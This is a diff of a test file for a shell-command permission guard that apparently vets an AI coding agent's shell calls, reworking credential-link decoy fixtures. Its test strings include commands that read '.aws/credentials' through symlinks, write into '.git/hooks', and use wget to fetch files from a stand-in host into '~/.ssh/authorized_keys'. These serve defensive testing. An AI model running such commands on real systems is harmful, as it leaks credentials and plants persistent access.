@@ -3249,7 +3249,9 @@ describe("r4 19, second pass: a directory the check cannot place, and a link bef
     "cd -P r4-19b/l/.. && git checkout notes.md",
     "git -C r4-19b/l -C .. checkout notes.md",
   ]);
-  expectR4("19b", "allow", ["(cd r4-19b/build && git status)", "git -C r4-19b/l/.. checkout main", "(cd r4-19b && git checkout -b r4-19b-new)"]);
+  // (Review 8, round 18, Mythos: a git `-C` whose walk crosses a link is the decider's, an accepted over-ask.)
+  expectR4("19b", "classify", ["git -C r4-19b/l/.. checkout main"]);
+  expectR4("19b", "allow", ["(cd r4-19b/build && git status)", "(cd r4-19b && git checkout -b r4-19b-new)"]);
   // (B5: pushd is outside the shape: the model.)
   expectR4("19b", "classify", ["pushd r4-19b/build && git log -1"]);
   // B3c: bash's `cd r4-19b/l/..` is `r4-19b` (bash 5.2.37), where no notes.md is: a branch name.
@@ -4605,9 +4607,12 @@ describe("r4 B3b 5: BASH_LOADABLES_PATH, workspace selectors, the unread-runner 
 // credential directory (`.aws`: nothing in it is a credential; the rules ask about the place),
 // a link to it (`cloud`), links whose `..` bash and the kernel read differently (`a/link`, and
 // `.git/lk`, which leads out of `.git`), and a file whose name holds a `$`.
-let b3cDir: string | undefined;
-const b3cProject = () => {
-  if (b3cDir) return b3cDir;
+// (Review 8, round 50: a project tool beside a link to a credential anywhere in the project asks, so the project tools'
+// placement checks run in a copy of the project without the decoy links.)
+const b3cDirs = new Map<boolean, string>();
+const b3cProject = (links = true) => {
+  const had = b3cDirs.get(links);
+  if (had) return had;
   const dir = b3Project();
   for (const d of [".aws", "a/real/deep"]) fs.mkdirSync(path.join(dir, d), { recursive: true });
   const files: Record<string, string> = {
@@ -4615,13 +4620,14 @@ const b3cProject = () => {
     ".env": "DECOY=1\n", ".aws/zzz": "DECOY\n", ".aws/credentials": "DECOY\n", "a/x": "x\n", "a/real/x": "x\n", "price$USD.txt": "1\n",
   };
   for (const [name, body] of Object.entries(files)) fs.writeFileSync(path.join(dir, name), body);
-  fs.symlinkSync(".aws", path.join(dir, "cloud"));
+  if (links) fs.symlinkSync(".aws", path.join(dir, "cloud"));
   fs.symlinkSync("real/deep", path.join(dir, "a", "link"));
-  return (b3cDir = dir);
+  b3cDirs.set(links, dir);
+  return dir;
 };
-const expectB3c = (id: string, want: Want | Want[], commands: string[]) => {
+const expectB3c = (id: string, want: Want | Want[], commands: string[], links = true) => {
   for (const c of commands) test(`r4 ${id}: ${Array.isArray(want) ? want.join(" or ") : want}: ${JSON.stringify(c)}`, async () => {
-    const dir = b3cProject();
+    const dir = b3cProject(links);
     const d = await decideShell(guard, new SessionState(dir), dir, c);
     const wants = Array.isArray(want) ? want : [want];
     assert.ok(wants.includes(kind(d)), `${c} -> ${d.effect} by ${d.by}: ${d.reason}`);
@@ -4671,9 +4677,9 @@ describe("r4 B3c 1: the directory a command runs in, as bash goes there", () => 
     "if true; then echo; cd sub; fi; cat zzz",
   ]);
   // Everyday forms: rule allows.
+  expectB3c("B3c-1", "allow", ["(cd src && make)"], false);
   expectB3c("B3c-1", "allow", [
     "(cd src; wc -l < main.c)",
-    "(cd src && make)",
     "cd src && ls && cd .. && ls",
     "mkdir -p out && cd out && ls",
     "cd a/link && cd .. && cat x",
@@ -4733,19 +4739,21 @@ describe("r4 B3c 5: a word with an expansion inside a bracket", () => {
 // (`.aws`), links at the top to them (`zzz`, `toplink`, `awslink`, `sub/link`, `other/zzz`), an
 // empty directory and a `parent` to replace. Each form below read the decoy in bash 5.2.37
 // (xcheck/orchestrator/where3-B3c.txt, xcheck/b3d/bash/) or is a decision only (`/dev/tcp`).
-let b3dDir: string | undefined;
-const b3dProject = () => {
-  if (b3dDir) return b3dDir;
+const b3dDirs = new Map<boolean, string>();
+const b3dProject = (links = true) => {
+  const had = b3dDirs.get(links);
+  if (had) return had;
   const dir = b3Project();
   for (const d of [".aws", "emptyd", "parent", "other"]) fs.mkdirSync(path.join(dir, d), { recursive: true });
   const files: Record<string, string> = { ".aws/zzz": "DECOY\n", ".aws/credentials": "DECOY\n", "src/main.c": "int main(void) { return 0; }\n", "src/notes.txt": "s\n", "sub/notes.txt": "u\n", "README.md": "readme\n" };
   for (const [name, body] of Object.entries(files)) fs.writeFileSync(path.join(dir, name), body);
-  for (const [link, to] of [["toplink", ".aws/credentials"], ["zzz", ".aws/zzz"], ["awslink", ".aws"], ["sub/link", "../.aws"], ["other/zzz", "../.aws/zzz"]]) fs.symlinkSync(to, path.join(dir, link));
-  return (b3dDir = dir);
+  if (links) for (const [link, to] of [["toplink", ".aws/credentials"], ["zzz", ".aws/zzz"], ["awslink", ".aws"], ["sub/link", "../.aws"], ["other/zzz", "../.aws/zzz"]]) fs.symlinkSync(to, path.join(dir, link));
+  b3dDirs.set(links, dir);
+  return dir;
 };
-const expectB3d = (id: string, want: Want | Want[], commands: string[]) => {
+const expectB3d = (id: string, want: Want | Want[], commands: string[], links = true) => {
   for (const c of commands) test(`r4 ${id}: ${Array.isArray(want) ? want.join(" or ") : want}: ${JSON.stringify(c)}`, async () => {
-    const dir = b3dProject();
+    const dir = b3dProject(links);
     const d = await decideShell(guard, new SessionState(dir), dir, c);
     const wants = Array.isArray(want) ? want : [want];
     assert.ok(wants.includes(kind(d)), `${c} -> ${d.effect} by ${d.by}: ${d.reason}`);
@@ -4800,8 +4808,8 @@ describe("r4 B3d-1: a cd that can fail leaves the shell where it was", () => {
     "echo start; cd src; cat main.c",
     "cd sub; cd ../src; cat main.c",
     "mv notes.txt n2.txt && cd src && cat main.c",
-    "cd src; make",
   ]);
+  expectB3d("B3d-1", "allow", ["cd src; make"], false);
 });
 
 describe("r4 B3d-2: a directory the call makes", () => {
@@ -4812,7 +4820,8 @@ describe("r4 B3d-2: a directory the call makes", () => {
     "tar -xf bundle.tar; mkdir -p out && cd out && cat zzz",
     "git stash pop; mkdir -p out && cd out && cat zzz",
   ]);
-  expectB3d("B3d-2", "allow", ["mkdir -p out && cd out && ls", "mkdir -p build && cd build && cmake ..", "echo go; mkdir -p out && cd out && cat ../README.md"]);
+  expectB3d("B3d-2", "allow", ["mkdir -p out && cd out && ls", "echo go; mkdir -p out && cd out && cat ../README.md"]);
+  expectB3d("B3d-2", "allow", ["mkdir -p build && cd build && cmake .."], false);
 });
 
 describe("r4 B3d-3: an unknown place is unknown for every program", () => {
@@ -4847,15 +4856,12 @@ describe("r4 B3d-3: an unknown place is unknown for every program", () => {
   // No name at stake: no operand, or a program whose operands are not files it opens. (B5: a cd
   // the plugin does not resolve is outside the shape, and the call goes to the model whole: no
   // reading of operands. These were rule allows; they are the known cost of that decision.)
+  expectB3d("B3d-3", "classify", ["cd \"$d\" && make", "cd \"$d\" && make build", "cd \"$d\" && npm test", "cd \"$d\" && npm run build"], false);
   expectB3d("B3d-3", "classify", [
     "cd \"$d\" && ls",
-    "cd \"$d\" && make",
-    "cd \"$d\" && make build",
     "cd \"$d\" && git status",
     "cd \"$d\" && git log -1",
     "cd \"$d\" && git diff",
-    "cd \"$d\" && npm test",
-    "cd \"$d\" && npm run build",
     "cd \"$d\" && echo done",
     "cd \"$d\" && pwd",
     "cd \"$d\" && sleep 1",
@@ -4914,21 +4920,23 @@ describe("r4 B3d-1b: a cd behind a descriptor copy that fails", () => {
 // and `$HOME/x/zzz` (the tests' throwaway home). The "ask" and "classify" forms of B5-1, B5-2 and
 // B5-3 were rule allows before this pass (ROUND4-SOL.md, ROUND4-SONNET.md; xcheck/b5/bash/ holds
 // what bash 5.2.37 did with them and decoy files).
-let b5Dir: string | undefined;
-const b5Project = () => {
-  if (b5Dir) return b5Dir;
+const b5Dirs = new Map<boolean, string>();
+const b5Project = (links = true) => {
+  const had = b5Dirs.get(links);
+  if (had) return had;
   const dir = b3Project();
   for (const d of [".aws", "tsrc", path.join(os.homedir(), "x")]) fs.mkdirSync(path.resolve(dir, d), { recursive: true });
   const files: Record<string, string> = { ".aws/zzz": "DECOY\n", ".aws/credentials": "DECOY\n", ".aws/5": "DECOY\n", "src/main.c": "int main(void) { return 0; }\n", "tsrc/main.c": "int x;\n", "README.md": "readme\n", [path.join(os.homedir(), "x", "zzz")]: "plain\n" };
   for (const [name, body] of Object.entries(files)) fs.writeFileSync(path.resolve(dir, name), body);
-  fs.symlinkSync(".aws/credentials", path.join(dir, "toplink"));
-  execFileSync("git", ["-C", dir, "add", "-f", "tsrc", "toplink", "README.md"], { stdio: "ignore" });
+  if (links) fs.symlinkSync(".aws/credentials", path.join(dir, "toplink"));
+  execFileSync("git", ["-C", dir, "add", "-f", "tsrc", ...(links ? ["toplink"] : []), "README.md"], { stdio: "ignore" });
   execFileSync("git", ["-C", dir, "-c", "user.name=t", "-c", "user.email=t@t", "commit", "-qm", "b5"], { stdio: "ignore" });
-  return (b5Dir = dir);
+  b5Dirs.set(links, dir);
+  return dir;
 };
-const expectB5 = (id: string, want: Want | Want[], commands: string[]) => {
+const expectB5 = (id: string, want: Want | Want[], commands: string[], links = true) => {
   for (const c of commands) test(`r4 ${id}: ${Array.isArray(want) ? want.join(" or ") : want}: ${JSON.stringify(c)}`, async () => {
-    const dir = b5Project();
+    const dir = b5Project(links);
     const d = await decideShell(guard, new SessionState(dir), dir, c);
     const wants = Array.isArray(want) ? want : [want];
     assert.ok(wants.includes(kind(d)), `${c} -> ${d.effect} by ${d.by}: ${d.reason}`);
@@ -4998,7 +5006,6 @@ describe("r4 B5-2: outside the shape, the call goes to the model whole, with one
     "d=$(echo .aws); cd \"$d\"; cut -f1 5",
     "d=$(echo .aws); cd \"$d\"; grep -r -eDECOY",
     "d=$(echo .aws); cd \"$d\"; grep -reDECOY",
-    "d=$(echo .aws); cd \"$d\"; rg -eDECOY",
     "d=$(echo .aws); cd \"$d\"; file -fzzz",
     "d=$(echo .aws); cd \"$d\"; cat ~+/zzz",
     "d=$(echo .aws); cd \"$d\"; cat -- ~+/zzz",
@@ -5012,6 +5019,8 @@ describe("r4 B5-2: outside the shape, the call goes to the model whole, with one
     "cd \"$d\" && git status",
     "cd - >/dev/null; wc -l README.md",
   ]);
+  // (Review 8, round 66: rg walks the project, which here holds `toplink`, a link to a credential: without it.)
+  expectB5("B5-2", "classify", ["d=$(echo .aws); cd \"$d\"; rg -eDECOY"], false);
   // What asked before for a reason of its own still asks.
   // (Council project review 2, round 62: a spelling the rules do not read (`unreadSpelling`) asks.)
   expectB5("B5-2", "ask", ["d=$(echo .aws); cd \"$d\"; tar -cf - -Tzzz"]);
@@ -5050,10 +5059,15 @@ describe("r4 B5-3: the current directory by another name", () => {
 });
 
 describe("r4 B5-4: everyday forms in the shape", () => {
+  // (Review 8, round 50: the project tools run in a copy of the project without `toplink`.)
   expectB5("B5-4", "allow", [
-    "cd \"$(git rev-parse --show-toplevel)\" && git add .",
     "cd \"$(git rev-parse --show-toplevel)\" && go test ./...",
     "cd \"$(git rev-parse --show-toplevel)\" && cargo build --release",
+    "cd src && rm -rf build && mkdir build && cd build && cmake .. && make",
+    "cd src && rm -rf build && mkdir -p build && cd build && cmake ..",
+  ], false);
+  expectB5("B5-4", "allow", [
+    "cd \"$(git rev-parse --show-toplevel)\" && git add .",
     "cd \"$(git rev-parse --show-toplevel)\" && wc -l README.md",
     "cd \"$(git rev-parse --show-toplevel)/src\" && wc -l main.c",
     "cd $(git rev-parse --show-toplevel) && wc -l README.md",
@@ -5065,8 +5079,6 @@ describe("r4 B5-4: everyday forms in the shape", () => {
     "cd ~/x && wc -l zzz",
     "cd \"$HOME/x\" && wc -l zzz",
     "cd $HOME/x && wc -l zzz",
-    "cd src && rm -rf build && mkdir build && cd build && cmake .. && make",
-    "cd src && rm -rf build && mkdir -p build && cd build && cmake ..",
     "cd src; ls() { cat main.c; }; ls",
     "cd -P src && wc -l main.c",
     "cd -- src && wc -l main.c",
@@ -6019,8 +6031,9 @@ describe("r4 N3d-2: `--` exempts a glob only behind words known to take no value
     "make && git blame -w -- *",
     "make && head -5 -- *",
     "make && grep -rn x -- *",
-    "make && git -C src log -- *",
   ]);
+  // (Review 8, round 23, Mythos: a glob beside a git `-C` is the decider's, an accepted over-ask.)
+  expectN3d("N3d-2", "plain", "classify", ["make && git -C src log -- *"]);
 });
 
 describe("r4 N3d-3: a bare unquoted expansion is judged as a glob", () => {
@@ -6259,7 +6272,7 @@ describe("r4 N3d-6: the helpers, line by line", () => {
 // (`.env`, `.aws/credentials` behind `src/zzz`), a link to /proc/self/cwd, and a remote `origin`
 // with a default branch (`origin/HEAD`), an upstream for `main` and a branch `topic` that is only
 // there.
-const b7Fixture = (name = "b7-") => {
+const b7Fixture = (name = "b7-", decoyLink = false) => {
   const dir = fs.mkdtempSync(path.join(tmp, name));
   const up = `${dir}.git`;
   const g = (...args: string[]) => execFileSync("git", ["-C", dir, ...args], { encoding: "utf8", stdio: ["ignore", "pipe", "pipe"] });
@@ -6310,9 +6323,11 @@ const b7Fixture = (name = "b7-") => {
   g("remote", "set-head", "origin", "main");
   g("fetch", "-q", "origin");
   // Decoys, and the link the place shape was read through.
+  // (Review 8, round 50: a project tool beside a link to a credential anywhere in the project asks, so the project
+  // tools' tests take a fixture without `src/zzz`.)
   file(".env", "DECOY=1\n");
   file(".aws/credentials", "DECOY-AWS\n");
-  fs.symlinkSync("../.aws/credentials", path.join(dir, "src", "zzz"));
+  if (decoyLink) fs.symlinkSync("../.aws/credentials", path.join(dir, "src", "zzz"));
   fs.symlinkSync("/proc/self/cwd", path.join(dir, "mylink"));
   execFileSync("tar", ["-cf", "a.tar", "f"], { cwd: dir });
   return { dir, g, file };
@@ -6355,6 +6370,9 @@ const b7After = (label: string, want: Want | Want[], commands: string[], fixture
 describe("r4 B7", () => {
   let shared: B7;
   const one = () => (shared ??= b7Fixture("b7-shared-"));
+  // (Review 8, round 50: the tests that read through `src/zzz` take a fixture that has it.)
+  let sharedLinked: B7 | undefined;
+  const linked = () => (sharedLinked ??= b7Fixture("b7-zzz-", true));
 
   describe("B7-1: the moment the session began is one moment", () => {
     test("r4 B7-1: the module takes one moment when it is loaded, and every session has it", () => {
@@ -6887,7 +6905,7 @@ describe("r4 B7", () => {
     let was: string;
     let f9: B7;
     before(() => {
-      f9 = b7Fixture("b7-proc-");
+      f9 = b7Fixture("b7-proc-", true);
       was = process.cwd();
       process.chdir(f9.dir);
     });
@@ -6947,26 +6965,26 @@ describe("r4 B7", () => {
     test("r4 B7-10: the shell has no CDPATH (the plugin took it out): a relative cd is followed", () =>
       withCdpath([], async () => {
         for (const c of ["cd src && wc -l main.c", "cd -P src && wc -l main.c", "git -C src status"]) {
-          const r = await b7Kind(one().dir, c);
+          const r = await b7Kind(linked().dir, c);
           assert.equal(r.kind, "allow", r.reason);
         }
-        const r = await b7Kind(one().dir, "cd src && cat zzz");
+        const r = await b7Kind(linked().dir, "cd src && cat zzz");
         assert.equal(r.kind, "ask", r.reason);
       }));
     test("r4 B7-10: the user keeps CDPATH for the shell: a relative cd is not followed, cd -P neither; ./x and /x are", () =>
       withCdpath(["CDPATH", "PS4"], async () => {
         for (const c of ["cd src && wc -l main.c", "cd -P src && wc -l main.c"]) {
-          const r = await b7Kind(one().dir, c);
+          const r = await b7Kind(linked().dir, c);
           assert.equal(r.kind, "classify", r.reason);
         }
-        for (const c of ["cd ./src && wc -l main.c", `cd ${one().dir}/src && wc -l main.c`, "cd ../ && ls"]) {
-          const r = await b7Kind(one().dir, c);
+        for (const c of ["cd ./src && wc -l main.c", `cd ${linked().dir}/src && wc -l main.c`, "cd ../ && ls"]) {
+          const r = await b7Kind(linked().dir, c);
           assert.equal(r.kind, "allow", r.reason);
         }
       }));
     test("r4 B7-10: every variable kept (the plugin's shell hook is off): as the user keeping it", () =>
       withCdpath(undefined, async () => {
-        const r = await b7Kind(one().dir, "cd src && wc -l main.c");
+        const r = await b7Kind(linked().dir, "cd src && wc -l main.c");
         assert.equal(r.kind, "classify", r.reason);
       }));
   });
@@ -7026,7 +7044,8 @@ describe("r4 B7", () => {
     // (Project review 7, round 43: a `.pem` proves it holds no key only by its text; this fixture
     // has none, so the certificate is named `.crt`.)
     b7Each("B7-11", "allow", ["curl --cacert ca.crt https://h.invalid/x", "wget -P out https://h.invalid/x.tgz", "wget -q --directory-prefix=sub https://h.invalid/x.tgz", "wget -qP sub https://h.invalid/x.tgz"], one);
-    b7Each("B7-11", "ask", ["curl --cacert .env https://h.invalid/x", "curl --cacert ~/.ssh/id_ed25519 https://h.invalid/x", "curl --cacert src/zzz https://h.invalid/x", "cd src && curl --cacert zzz https://h.invalid/x", "curl --cacert .e* https://h.invalid/x", "wget -P .git/hooks https://h.invalid/pre-commit", "wget -q -P .git https://h.invalid/config", "wget -P sub https://h.invalid/.env", "wget -P ~/.ssh https://h.invalid/authorized_keys"], one);
+    b7Each("B7-11", "ask", ["curl --cacert .env https://h.invalid/x", "curl --cacert ~/.ssh/id_ed25519 https://h.invalid/x", "curl --cacert .e* https://h.invalid/x", "wget -P .git/hooks https://h.invalid/pre-commit", "wget -q -P .git https://h.invalid/config", "wget -P sub https://h.invalid/.env", "wget -P ~/.ssh https://h.invalid/authorized_keys"], one);
+    b7Each("B7-11", "ask", ["curl --cacert src/zzz https://h.invalid/x", "cd src && curl --cacert zzz https://h.invalid/x"], linked);
     // The options that stay asks (their whole effect is not computed).
     b7Each("B7-11", "ask", ["curl --capath certs https://h.invalid/x", "curl --proto =https https://h.invalid/x", "curl --proto-default https h.invalid/x", "curl --proto-redir =all -L https://h.invalid/x", "wget --cut-dirs=1 https://h.invalid/a/b", "wget -E https://h.invalid/x", "wget -r https://h.invalid/x", "wget -x https://h.invalid/x", "wget -nH https://h.invalid/x", "wget --ca-certificate=ca.crt https://h.invalid/x"], one, (reason) => assert.match(reason, /not on the list of options that only fetch/));
     // A run word that is a glob with no match is the word as written: a file the call makes.
@@ -7120,8 +7139,8 @@ describe("r4 16: what the rules deny on the text as issued stays denied", () => 
 // helper (`./cat`, `bin/sort`), a helper in a directory of its own (`lib/`) that scripts in
 // sibling directories load, a package whose test runs a sibling package, a makefile in a
 // directory that runs a file of another.
-const b8Fixture = (name = "b8-") => {
-  const f = b7Fixture(name);
+const b8Fixture = (name = "b8-", decoyLink = false) => {
+  const f = b7Fixture(name, decoyLink);
   f.file("cat", "#!/bin/sh\n. ./helper.sh\n", 0o755);
   f.file("helper.sh", "echo OLD-helper\n", 0o755);
   f.file("bin/sort", "#!/bin/sh\n. ./helper.sh\n", 0o755);
@@ -7155,6 +7174,9 @@ const b8After = async (f: B7, edit: string, commands: string[], want: Want | Wan
 describe("r4 B8", () => {
   let shared: B7;
   const one = () => (shared ??= b8Fixture("b8-shared-"));
+  // (Review 8, round 50: the tests that read through `src/zzz` take a fixture that has it.)
+  let sharedLinked: B7 | undefined;
+  const linked = () => (sharedLinked ??= b8Fixture("b8-zzz-", true));
   const d = decideModule as any;
 
   describe("B8-1: the safe list is asked about the program that really runs", () => {
@@ -7509,7 +7531,7 @@ describe("r4 B8", () => {
     let f4: B7;
     const was = process.cwd();
     before(() => {
-      f4 = b8Fixture("b8-4-");
+      f4 = b8Fixture("b8-4-", true);
       // The deciding process stands in the project, as opencode's does.
       process.chdir(f4.dir);
     });
@@ -7935,7 +7957,7 @@ describe("r4 B8", () => {
       "cd src && rsync --files-from=zzz . dest",
       "cd src && git commit -Fzzz",
       "cd src && git blame -Szzz ../f",
-    ], one, (reason) => assert.match(reason, /credential|protected|\.env|id_ed25519/));
+    ], linked, (reason) => assert.match(reason, /credential|protected|\.env|id_ed25519/));
     // The same options with a file that holds no secret, and their neighbours, stay.
     b7Each("B8-8", "allow", ["date -f names.txt", "date -d tomorrow", "date -d'next friday'", "date -dfriday", "date +%s", "date -u +%FT%TZ", "date -r f", "hexdump -C f", "hexdump -n 16 f", "hexdump -e '\"%x\"' f", "git ls-files", "git ls-files -o --exclude-standard", "git ls-files -o -X .gitignore", "git grep -n x", "git grep -f names.txt", "git add --pathspec-from-file=names.txt", "git log --format=%f -1",
       // A short letter that takes a value ends the cluster: what follows is its value, not a list.
@@ -8013,8 +8035,8 @@ describe("r4 B8", () => {
 });
 
 // ---- Group B, ninth pass ----
-const b9Fixture = (name = "b9-") => {
-  const f = b8Fixture(name);
+const b9Fixture = (name = "b9-", decoyLink = false) => {
+  const f = b8Fixture(name, decoyLink);
   f.file("run.sh", "#!/bin/sh\n. ./lib/helper.sh\n", 0o755);
   f.file("AGENTS.md", "agents\n");
   f.file("member", "x\n");
@@ -8036,6 +8058,9 @@ const b9Unseen = (c: string) => {
 describe("r4 B9", () => {
   let shared: B7;
   const one = () => (shared ??= b9Fixture("b9-shared-"));
+  // (Review 8, round 50: the tests that read through `src/zzz` take a fixture that has it.)
+  let sharedLinked: B7 | undefined;
+  const linked = () => (sharedLinked ??= b9Fixture("b9-zzz-", true));
 
   describe("B9-1: one unzip reader", () => {
     // Info-ZIP unzip 6.0 reads its options before the archive only; after it only `-d` and `-x`.
@@ -8185,7 +8210,7 @@ describe("r4 B9", () => {
       "cd .git/hooks && rm $PWD/pre-commit", "cd .git/hooks && truncate -s0 $PWD/pre-commit", "cd .git/hooks && exec > $PWD/pre-commit", "cd .git && echo x > $PWD/config", "cd .git && echo x > $PWD/HEAD",
       "cd src && cd ../.git && echo x > $PWD/hooks/pre-commit", "cd .git/hooks && echo x > $PWD/../config", "cd .git/hooks && gzip -c ../../f > $PWD/pre-commit.gz", "pushd .git/hooks && echo x > $PWD/pre-commit",
       "cd src && cat $PWD/zzz", "cd src && echo x > $PWD/../AGENTS.md",
-    ], one);
+    ], linked);
     // Where the directory is not known, or the word is no plain `$PWD/…`, the model.
     // (Another expansion after it: not placed. A write of such a word the rules ask about on their
     // own; `ls` of it is the model's here only.)
